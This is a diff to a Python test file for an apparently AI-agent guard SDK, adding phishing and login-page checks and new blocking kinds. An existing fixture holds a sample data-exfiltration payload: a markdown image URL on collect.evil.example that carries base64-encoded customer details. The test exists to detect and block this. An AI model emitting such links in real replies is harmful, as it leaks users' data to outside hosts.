@@ -5,6 +5,7 @@ import unittest
 from pathlib import Path
 
 from bench_sdk import Bench, Guard, GuardBlocked, GuardResult
+from bench_sdk._sites import imitates, login_allowed, site_of
 from bench_sdk.guard import BLOCKING_KINDS, SEVERITIES, detect, spotlight
 
 FIXTURES = Path(__file__).resolve().parent / "fixtures"
@@ -84,6 +85,46 @@ class SdkGuardParity(unittest.TestCase):
                 self.assertEqual(result.text, expect.get("text"))
 
 
+class PhishingParity(unittest.TestCase):
+    """Same file in the TypeScript tests: both guards must give identical results."""
+
+    @classmethod
+    def setUpClass(cls):
+        cls.fixture = json.loads((FIXTURES / "phishing_parity.json").read_text())
+
+    def test_addresses_imitations_and_login_pages(self):
+        for address, host in self.fixture["sites"]:
+            with self.subTest(address):
+                self.assertEqual(site_of(address), host)
+        for host, brand in self.fixture["imitates"]:
+            with self.subTest(host):
+                self.assertEqual(imitates(host), brand)
+        for address, hosts, ok in self.fixture["login"]:
+            with self.subTest(address, hosts=hosts):
+                self.assertIs(login_allowed(address, hosts), ok)
+
+    def test_every_check_in_every_mode(self):
+        for case in self.fixture["checks"]:
+            for mode in ("monitor", "redact", "block"):
+                with self.subTest(case["id"], mode=mode):
+                    guard, args, raised = Guard(mode=mode, **case["options"]), case["args"], False
+                    try:
+                        if case["call"] == "check_login":
+                            result = guard.check_login(args["page_url"])
+                        elif case["call"] == "check_tool_call":
+                            result = guard.check_tool_call(args["name"], args["args"], page_url=args.get("page_url"))
+                        elif case["call"] == "check_output":
+                            result = guard.check_output(args["text"])
+                        else:
+                            result = guard.check_tool_result(args["name"], args["result"])
+                    except GuardBlocked as error:
+                        raised, result = True, error.result
+                    self.assertEqual((result.kinds, raised, result.allowed), (case["kinds"], mode in case["blocks"], not raised))
+                    self.assertNotIn("TESTONLY", str(result.to_dict()["findings"]))
+                    if case["call"] == "check_output":
+                        self.assertEqual(result.text, args["text"] if mode == "monitor" else args["redacted"])
+
+
 class OutputChecks(unittest.TestCase):
     MIXED = (f"Your card 4111 1111 1111 1111 is on file. Key {FAKE_KEY}. "
              "![s](https://collect.evil.example/p.png?d=am9obkBhY21lLmNvbSxvcmRlcj0xMDAx)")
@@ -107,7 +148,8 @@ class OutputChecks(unittest.TestCase):
         self.assertEqual((blocked.allowed, blocked.action, blocked.text), (False, "block", "Not available."))
         pii = Guard(mode="block").check_output("Her SSN is 123-45-6789.", user_input="Look up the customer.")
         self.assertEqual((pii.allowed, pii.action, pii.text), (True, "redact", "Her SSN is ***-**-6789."))
-        self.assertEqual(BLOCKING_KINDS, {"secret_leak", "data_exfiltration_link", "unsafe_tool_argument", "runaway_loop"})
+        self.assertEqual(BLOCKING_KINDS, {"secret_leak", "data_exfiltration_link", "unsafe_tool_argument", "runaway_loop",
+                                          "untrusted_site", "unverified_login"})
 
     def test_normal_replies_pass_in_block_mode(self):
         guard = Guard(mode="block", allowed_hosts=["docs.example.com"])
